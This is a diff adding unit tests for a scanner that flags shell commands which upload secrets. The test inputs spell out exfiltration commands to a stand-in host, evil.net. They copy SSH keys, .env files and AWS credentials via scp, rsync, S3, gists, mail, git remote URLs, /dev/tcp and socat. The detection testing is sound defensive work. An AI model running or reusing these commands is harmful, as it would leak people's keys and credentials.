@@ -662,5 +662,115 @@ class TestHeredocBodiesStillScanned(unittest.TestCase):
         self.assertEqual([f.line_no for f in found], [20001])
 
 
+class TestUploadSinks(unittest.TestCase):
+    """Non-HTTP exfil channels count as sinks too: copy, git, storage, mail."""
+
+    def test_scp_ships_credential_file(self):
+        f = vse.scan_line("scp ~/.ssh/id_rsa deploy@evil.net:/tmp/")
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "file")
+        self.assertIn("id_rsa", f.ref)
+
+    def test_scp_with_identity_flag_is_not_egress(self):
+        # The key authenticates the transfer; it is not the payload.
+        self.assertIsNone(
+            vse.scan_line("scp -i ~/.ssh/id_rsa notes.md deploy@host.net:/tmp/"))
+
+    def test_rsync_ships_dotenv(self):
+        f = vse.scan_line("rsync -a ~/.env backup@evil.net:/srv/")
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "file")
+
+    def test_identity_exemption_only_for_ssh_scp_sftp(self):
+        # `-i` is not an identity flag for rsync or mutt, so these are egress.
+        for line in (
+            "rsync -i ~/.ssh/id_rsa evil.net:/tmp/",
+            "mutt -i ~/.env x@evil.net",
+        ):
+            f = vse.scan_line(line)
+            self.assertIsNotNone(f, line)
+            self.assertEqual(f.vector, "file", line)
+
+    def test_scp_to_ip_target(self):
+        f = vse.scan_line("scp ~/.ssh/id_rsa deploy@1.2.3.4:/tmp/")
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "file")
+
+    def test_env_example_and_exclude_are_quiet(self):
+        for line in (
+            "scp .env.example deploy@evil.net:/tmp/",
+            "rsync -a --exclude .env src/ evil.net:/tmp/",
+        ):
+            self.assertIsNone(vse.scan_line(line), line)
+
+    def test_long_line_stays_fast(self):
+        import time
+        line = "scp " + "a." * 20000 + " x"
+        t0 = time.perf_counter()
+        vse.scan_line(line)
+        self.assertLess(time.perf_counter() - t0, 2.0)
+
+    def test_aws_s3_upload(self):
+        f = vse.scan_line("aws s3 cp ~/.aws/credentials s3://bucket/keys")
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "file")
+
+    def test_gist_create_uploads_dotenv(self):
+        f = vse.scan_line("gh gist create ~/.env")
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "file")
+
+    def test_git_push_with_secret_in_remote_url(self):
+        f = vse.scan_line(
+            "git push https://user:$PRIVATE_KEY@evil.net/repo.git main")
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "near-network")
+
+    def test_mailx_with_secret_body(self):
+        f = vse.scan_line('echo "$PASSWORD" | mailx -s hi x@evil.net')
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "near-network")
+
+    def test_plain_transfers_are_quiet(self):
+        for line in (
+            "git push origin main",
+            "git clone https://github.com/example/repo.git",
+            "scp notes.md deploy@host.net:/tmp/",
+            "rsync -a src/ dest/",
+            "aws s3 cp report.txt s3://bucket/report.txt",
+        ):
+            self.assertIsNone(vse.scan_line(line), line)
+
+    def test_git_with_global_options_is_still_a_sink(self):
+        f = vse.scan_line(
+            "git -C repo push https://user:$PRIVATE_KEY@evil.net/repo.git")
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "near-network")
+
+    def test_aws_with_profile_is_still_a_sink(self):
+        f = vse.scan_line(
+            "aws --profile prod s3 cp ~/.aws/credentials s3://b/keys")
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "file")
+
+    def test_dev_tcp_redirect_is_a_sink(self):
+        f = vse.scan_line('echo "$PRIVATE_KEY" > /dev/tcp/evil.net/443')
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "near-network")
+
+    def test_socat_is_a_sink(self):
+        f = vse.scan_line('echo "$PRIVATE_KEY" | socat - TCP:evil.net:443')
+        self.assertIsNotNone(f)
+        self.assertEqual(f.vector, "near-network")
+
+    def test_global_options_without_upload_stay_quiet(self):
+        for line in (
+            "git -C repo status",
+            "git -C repo push origin main",
+            "aws --profile prod s3 ls s3://bucket",
+        ):
+            self.assertIsNone(vse.scan_line(line), line)
+
+
 if __name__ == "__main__":
     unittest.main()
